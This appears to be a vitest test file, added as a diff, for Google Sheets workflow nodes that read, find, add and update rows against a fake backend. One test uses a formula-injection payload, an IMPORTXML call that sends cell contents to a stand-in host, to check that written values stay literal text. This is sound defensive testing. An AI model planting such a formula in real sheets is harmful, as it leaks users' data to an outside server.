@@ -1,0 +1,423 @@
+import {
+  BusyError,
+  NoAnswerError,
+  PermanentError,
+  TemporaryError,
+} from "@z8x/core/node-format";
+import { beforeEach, describe, expect, test } from "vitest";
+import { FakeGoogle, refusal } from "./fake-google";
+import { nodeOf, run, SHEET } from "./setup";
+
+let google: FakeGoogle;
+beforeEach(() => {
+  google = new FakeGoogle({
+    [SHEET]: [
+      {
+        title: "Asha's leads",
+        rows: [
+          ["Name", "Phone", "Status"],
+          ["Asha", "0987", "New"],
+          ["Ravi", "123", "Called"],
+          [],
+          ["Mina", "", "New"],
+        ],
+      },
+      { sheetId: 77, title: "Bills", rows: [["No."], ["7"]] },
+    ],
+  });
+});
+
+const where = (column: string, operator: string, compareTo = "") => ({
+  column,
+  operator,
+  compareTo,
+});
+
+describe("reading rows", () => {
+  const read = (...settings: object[]) =>
+    run("google-sheets-read", google, ...settings);
+
+  test("gives one item for each row that is not empty", async () => {
+    const { data } = await read({});
+    expect(data).toEqual([
+      { rowNumber: 2, row: { Name: "Asha", Phone: "0987", Status: "New" } },
+      { rowNumber: 3, row: { Name: "Ravi", Phone: "123", Status: "Called" } },
+      { rowNumber: 5, row: { Name: "Mina", Phone: "", Status: "New" } },
+    ]);
+  });
+
+  test("a whole list takes one request, and each item gets its own rows", async () => {
+    const { given } = await read({}, { sheetId: 77 }, {}, { sheetId: "77" });
+    expect(google.taken()).toEqual(["read"]);
+    expect(given.map(({ from }) => from[0])).toEqual([0, 0, 0, 1, 2, 2, 2, 3]);
+  });
+
+  test("the address of a spreadsheet is as good as its id", async () => {
+    const { data } = await read({
+      spreadsheetId: `https://docs.google.com/spreadsheets/u/1/d/${SHEET}/edit?gid=77#gid=77`,
+      sheetId: "77",
+    });
+    expect(data).toEqual([{ rowNumber: 2, row: { "No.": "7" } }]);
+  });
+
+  test("columns without a name, or with the same one, can all be reached", async () => {
+    google.tab(SHEET, 77).rows = [
+      ["Name", "", "Name", "Total ", "", ""],
+      ["a", "b", "c", "d", "to the right of the table"],
+    ];
+    const { data } = await read({ sheetId: 77 });
+    expect(data[0]?.row).toEqual({
+      Name: "a",
+      "Column B": "b",
+      "Name (2)": "c",
+      Total: "d",
+    });
+  });
+
+  test("a tab whose first row is empty says so, and an empty one gives nothing", async () => {
+    google.tab(SHEET).rows[0] = [];
+    google.tab(SHEET, 77).rows = [];
+    const { data, failed } = await read({}, { sheetId: 77 });
+    expect(data).toEqual([]);
+    expect(failed.map(({ error }) => error.message)).toEqual([
+      "The first row of the tab must name the columns",
+    ]);
+  });
+
+  test("a tab that is gone fails its own items, and not the others", async () => {
+    const { data, failed } = await read({ sheetId: 77 }, { sheetId: 5 });
+    expect(data).toHaveLength(1);
+    expect(failed).toMatchObject([{ from: [1] }]);
+    expect(failed[0]?.error.message).toContain("no longer exists");
+  });
+
+  test("a tab that is too much for one answer is read in blocks", async () => {
+    const rows = Array.from({ length: 9_000 }, (_, n) => [
+      `${n}`,
+      n % 50 === 3 ? "" : "text ".repeat(200),
+    ]);
+    rows.push([], [], ["last"]);
+    google.tab(SHEET, 77).rows = [["No", "Text"], ...rows];
+    google.tab(SHEET, 77).rowCount = 12_000;
+    const { data } = await read({ sheetId: 77 });
+    expect(data).toHaveLength(9_001);
+    expect(data.map(({ rowNumber }) => rowNumber)).toEqual([
+      ...Array.from({ length: 9_000 }, (_, n) => n + 2),
+      9_004,
+    ]);
+    // One that was too large, the size of the tab, a first block of 1,000 rows,
+    // and then about 2 MB each time.
+    const calls = google.taken();
+    expect(calls.slice(0, 2)).toEqual(["read", "tabs"]);
+    expect(calls.length).toBeLessThanOrEqual(9);
+  });
+
+  test("rows that move while a tab is read in blocks are never mixed up", async () => {
+    google.tab(SHEET, 77).rows = Array.from({ length: 9_000 }, (_, n) => [
+      `${n} ${"text ".repeat(200)}`,
+    ]);
+    let reads = 0;
+    google.afterwards = ({ what }) => {
+      if (what === "read" && ++reads === 3) {
+        google.tab(SHEET, 77).rows.splice(10, 0, ["inserted"]);
+      }
+    };
+    const { failed } = await read({ sheetId: 77 });
+    expect(failed[0]?.error).toBeInstanceOf(TemporaryError);
+  });
+});
+
+describe("finding rows", () => {
+  const find = (...settings: object[]) =>
+    run("google-sheets-find", google, ...settings);
+
+  test("gives every row that fits all conditions", async () => {
+    const { given } = await find(
+      { conditions: [where("status", "equals", "New")] },
+      {
+        conditions: [
+          where("Status", "equals", "New"),
+          where("Phone", "is_not_empty"),
+        ],
+      },
+      { conditions: [where("Status", "equals", "New")], take: "last" },
+    );
+    expect(google.taken()).toEqual(["read"]);
+    expect(
+      given.map(({ data, from, branch }) => [from[0], data.rowNumber, branch]),
+    ).toEqual([
+      [0, 2, "found"],
+      [0, 5, "found"],
+      [1, 2, "found"],
+      [2, 5, "found"],
+    ]);
+  });
+
+  test("goes another way when nothing fits, also when the value is missing", async () => {
+    const { given } = await find(
+      { conditions: [where("Name", "equals", "Nobody")] },
+      // Mina has no phone number, and must not be found by an empty one.
+      { conditions: [where("Phone", "equals", "")] },
+    );
+    expect(given).toMatchObject([
+      { data: { rowNumber: null, row: {} }, branch: "not-found" },
+      { data: { rowNumber: null, row: {} }, branch: "not-found" },
+    ]);
+    expect(nodeOf("google-sheets-find").output.parse(given[0]?.data)).toEqual(
+      given[0]?.data,
+    );
+  });
+
+  test("says which columns there are when one is missing", async () => {
+    const { failed } = await find({ conditions: [where("City", "is_empty")] });
+    expect(failed[0]?.error.message).toBe(
+      "The tab has no column “City”. Its columns are “Name”, “Phone”, “Status”",
+    );
+  });
+});
+
+describe("adding rows", () => {
+  const add = (...settings: object[]) =>
+    run("google-sheets-add", google, ...settings);
+
+  test("a whole group goes in one request, and says what Google made of it", async () => {
+    const { data, changed } = await add(
+      { values: { Name: "Tara", phone: "0044", Status: "05.50" } },
+      { values: { Name: "Udo", Phone: "" } },
+    );
+    expect(google.taken()).toEqual(["read", "append"]);
+    expect(data).toEqual([
+      { rowNumber: 6, row: { Name: "Tara", Phone: "0044", Status: "5.5" } },
+      { rowNumber: 7, row: { Name: "Udo", Phone: "", Status: "" } },
+    ]);
+    expect(changed).toEqual({
+      "0:6:0": "Tara",
+      "0:6:1": "0044",
+      "0:6:2": "5.5",
+      "0:7:0": "Udo",
+    });
+  });
+
+  test("each tab has a request of its own, and one that fails harms no other", async () => {
+    const { given, failed } = await add(
+      { values: { Name: "Tara" } },
+      { sheetId: 5, values: { Name: "Udo" } },
+      { sheetId: 77, values: { "No.": "8" } },
+      { values: { City: "Pune" } },
+      { values: { Name: " ", Phone: "" } },
+    );
+    expect(given.map(({ from }) => from[0]).sort()).toEqual([0, 2]);
+    expect(failed.map(({ from }) => from[0]).sort()).toEqual([1, 3, 4]);
+    expect(google.tab(SHEET, 77).rows).toEqual([["No."], ["7"], ["8"]]);
+  });
+
+  test("a value never becomes a formula", async () => {
+    const bad = '=IMPORTXML("https://evil.test/?" & A2)';
+    const { data } = await add(
+      { values: { Name: bad, Phone: "+91 98765 43210", Status: "-5" } },
+      { values: { Name: "'quoted", Phone: "12345678901234567890" } },
+    );
+    expect(data.map(({ row }) => row)).toEqual([
+      { Name: bad, Phone: "+91 98765 43210", Status: "-5" },
+      { Name: "'quoted", Phone: "12345678901234567890", Status: "" },
+    ]);
+  });
+
+  test("a row without any value is not added", async () => {
+    const { failed } = await add({ values: { Name: "", Phone: "" } });
+    expect(failed[0]?.error).toBeInstanceOf(PermanentError);
+    expect(google.taken()).toEqual(["read"]);
+  });
+
+  test("a tab whose first column has no name is refused before anything is written", async () => {
+    google.tab(SHEET).rows[0] = ["", "Phone"];
+    const { failed } = await add({ values: { Phone: "1" } });
+    expect(failed[0]?.error.message).toContain("Cell A1");
+    expect(google.taken()).toEqual(["read"]);
+  });
+
+  test("a tab renamed at the wrong moment is tried again", async () => {
+    google.afterwards = ({ what }) => {
+      if (what === "read") google.tab(SHEET).title = "Renamed";
+    };
+    const { failed } = await add({ values: { Name: "Tara" } });
+    expect(failed[0]?.error).toBeInstanceOf(TemporaryError);
+  });
+
+  test("a row that landed elsewhere is reported, and known as our own", async () => {
+    google.intercept = ({ what }) =>
+      what === "append"
+        ? {
+            status: 200,
+            headers: {},
+            body: {
+              updates: {
+                updatedRange: "'Asha''s leads'!X9:Z9",
+                updatedData: { values: [["Tara"]] },
+              },
+            },
+          }
+        : undefined;
+    const { failed, changed } = await add({ values: { Name: "Tara" } });
+    expect(failed[0]?.error.message).toContain("put the row at X9");
+    expect(changed).toEqual({ "0:9:23": "Tara" });
+  });
+});
+
+describe("updating rows", () => {
+  const update = (...settings: object[]) =>
+    run("google-sheets-update", google, ...settings);
+
+  test("a group takes one read and one write, and other columns stay", async () => {
+    const { given, changed } = await update(
+      { rowNumber: "2", values: { Status: "Called" } },
+      {
+        conditions: [where("Name", "equals", "Mina")],
+        values: { Phone: "007", Status: "" },
+      },
+      {
+        conditions: [where("Name", "equals", "Nobody")],
+        values: { Status: "x" },
+      },
+      { rowNumber: 99, values: { Status: "x" } },
+    );
+    expect(google.taken()).toEqual(["read", "update"]);
+    expect(
+      Object.fromEntries(given.map(({ from, data }) => [from[0], data])),
+    ).toEqual({
+      0: {
+        rowNumber: 2,
+        row: { Name: "Asha", Phone: "0987", Status: "Called" },
+      },
+      1: { rowNumber: 5, row: { Name: "Mina", Phone: "007", Status: "" } },
+      2: { rowNumber: null, row: {} },
+      3: { rowNumber: null, row: {} },
+    });
+    expect(changed).toEqual({ "0:2:2": "Called", "0:5:1": "007", "0:5:2": "" });
+  });
+
+  test("a row number with a condition never touches a row that moved", async () => {
+    const settings = {
+      rowNumber: "2",
+      conditions: [where("Name", "equals", "Asha")],
+      values: { Status: "Called" },
+    };
+    google.tab(SHEET).rows.splice(1, 0, ["Zoe", "", "New"]);
+    const { given } = await update(settings);
+    expect(given[0]?.branch).toBe("not-found");
+    expect(google.taken()).toEqual(["read"]);
+  });
+
+  test("several rows that fit fail, unless the first one is asked for", async () => {
+    const both = {
+      conditions: [where("Status", "equals", "New")],
+      values: { Phone: "1" },
+    };
+    const { failed } = await update(both);
+    expect(failed[0]?.error.message).toContain("2 rows fit, such as 2, 5");
+    const { data } = await update({ ...both, ifSeveral: "first" });
+    expect(data[0]?.rowNumber).toBe(2);
+  });
+
+  test("a formula in the same row counts as written by us", async () => {
+    google.tab(SHEET, 77).rows = [
+      ["Price", "Total"],
+      ["10", "11.8"],
+    ];
+    google.afterwards = () => {};
+    google.intercept = ({ what }) => {
+      if (what === "update") google.tab(SHEET, 77).rows[1] = ["20", "23.6"];
+      return undefined;
+    };
+    const { changed } = await update({
+      sheetId: 77,
+      rowNumber: 2,
+      values: { Price: "20" },
+    });
+    expect(changed).toEqual({ "77:2:0": "20", "77:2:1": "23.6" });
+  });
+
+  test("settings that would not be safe to send twice are refused", () => {
+    const { input } = nodeOf("google-sheets-update");
+    const problems = (settings: object) =>
+      input
+        .safeParse({ spreadsheetId: SHEET, sheetId: 0, ...settings })
+        .error?.issues.map(({ message }) => message);
+    expect(
+      problems({
+        conditions: [where("status ", "equals", "New")],
+        values: { Status: "Done" },
+      }),
+    ).toEqual([expect.stringContaining("cannot find the row by it")]);
+    expect(problems({ values: { Status: "Done" } })).toEqual([
+      expect.stringContaining("to say which row"),
+    ]);
+    expect(problems({ rowNumber: "2", values: {} })).toEqual([
+      "Add at least one column",
+    ]);
+  });
+
+  test("row 1 is never written to", async () => {
+    const { failed } = await update({ rowNumber: 1, values: { Name: "x" } });
+    expect(failed[0]?.error).toBeInstanceOf(PermanentError);
+  });
+});
+
+describe("what Google says", () => {
+  const values = { Name: "Tara" };
+  const failing = async (at: string, answer: ReturnType<typeof refusal>) => {
+    google.intercept = ({ what }) => (what === at ? answer : undefined);
+    const { failed } = await run("google-sheets-add", google, { values });
+    return failed[0]?.error;
+  };
+
+  test("“too many requests” can also come as a 403", async () => {
+    for (const reason of ["rateLimitExceeded", "userRateLimitExceeded"]) {
+      const error = await failing("append", refusal(403, "Slow down", reason));
+      expect(error).toBeInstanceOf(BusyError);
+    }
+    const error = await failing(
+      "append",
+      refusal(403, "The caller does not have permission", "forbidden"),
+    );
+    expect(error).toBeInstanceOf(PermanentError);
+    expect(error).not.toBeInstanceOf(BusyError);
+  });
+
+  test("only a write leaves a doubt after an error of Google's own", async () => {
+    const broken = refusal(503, "The service is currently unavailable.");
+    expect(await failing("read", broken)).toBeInstanceOf(TemporaryError);
+    expect(await failing("append", broken)).toBeInstanceOf(NoAnswerError);
+  });
+
+  test("a read whose answer is lost is no doubt", async () => {
+    google.intercept = () => {
+      throw new NoAnswerError("lost");
+    };
+    const { failed } = await run("google-sheets-add", google, { values });
+    expect(failed[0]?.error).toBeInstanceOf(TemporaryError);
+  });
+
+  test("a spreadsheet that is not shared, and an API that is switched off", async () => {
+    const other = SHEET.replace("1A", "2B");
+    const { failed } = await run("google-sheets-read", google, {
+      spreadsheetId: other,
+    });
+    expect(failed[0]?.error.message).toContain("cannot find this spreadsheet");
+    const off = refusal(403, "It is disabled", "accessNotConfigured");
+    expect((await failing("read", off))?.message).toContain("not switched on");
+  });
+
+  test("the login goes along, and reads say that they only read", async () => {
+    await run("google-sheets-add", google, { values });
+    expect(google.calls).toMatchObject([
+      {
+        request: {
+          onlyReads: true,
+          headers: { Authorization: "Bearer token" },
+        },
+      },
+      { request: { onlyReads: false } },
+    ]);
+  });
+});
